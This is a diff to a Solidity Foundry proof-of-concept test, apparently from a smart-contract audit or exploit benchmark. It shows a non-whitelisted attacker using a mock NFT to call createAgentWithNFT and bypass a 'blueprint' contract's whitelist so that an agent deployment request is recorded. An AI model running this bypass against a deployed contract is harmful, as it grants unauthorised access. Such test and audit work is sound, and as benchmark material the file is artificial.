@@ -8,51 +8,33 @@ contract Exploit_201_L00_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
 
-        address attacker = vm.addr(0xA11CE);
-        uint256 tokenId = 1;
-        bytes32 projectId = keccak256("attacker-nft-project");
+        address attacker = address(0xA11CE2);
+        _attacker(attacker);
 
         MockERC721 nft = new MockERC721();
+        uint256 tokenId = 777;
         nft.mint(attacker, tokenId);
         blueprint.setNFTContractAddress(address(nft));
 
+        bytes32 pid = keccak256("whitelist-bypass-project");
         assertFalse(blueprint.isWhitelistUser(attacker), "attacker should not be whitelisted");
-
-        _assertWhitelistPathReverts(attacker, tokenId);
 
         bytes memory data = abi.encodeWithSignature(
             "createAgentWithNFT(bytes32,string,address,string,uint256)",
-            projectId,
-            "base64Proposal",
+            pid,
+            "eyJ0eXBlIjoiREEifQ==",
             address(0),
-            "https://server.example",
+            "https://app.crestal.network",
             tokenId
         );
 
         vm.prank(attacker);
         bool ok = _bypass("nonWhitelistedCreatesAgent", address(blueprint), data);
-
         assertTrue(ok, "bypass failed");
-        assertFalse(blueprint.isWhitelistUser(attacker), "attacker should still not be whitelisted");
-        assertTrue(blueprint.getLatestDeploymentRequestID(attacker) != bytes32(0), "no deployment request recorded");
 
-        (, , bytes32[] memory deploymentIds) = blueprint.getProjectInfo(projectId);
-        assertEq(deploymentIds.length, 1, "agent deployment not recorded");
-    }
-
-    function _assertWhitelistPathReverts(address attacker, uint256 tokenId) private {
-        bytes32 otherProjectId = keccak256("whitelist-path-project");
-        bytes memory data = abi.encodeWithSignature(
-            "createAgentWithWhitelistUsers(bytes32,string,address,string,uint256)",
-            otherProjectId,
-            "base64Proposal",
-            address(0),
-            "https://server.example",
-            tokenId
-        );
-
-        vm.prank(attacker);
-        (bool ok,) = address(blueprint).call(data);
-        assertFalse(ok, "whitelist path should revert for non-whitelisted user");
+        assertEq(blueprint.getLatestUserProjectID(attacker), pid, "agent not created for attacker");
+        assertTrue(blueprint.getLatestDeploymentRequestID(attacker) != bytes32(0), "no deployment request");
+        (, , bytes32[] memory reqs) = blueprint.getProjectInfo(pid);
+        assertGt(reqs.length, 0, "no deployment request recorded");
     }
 }
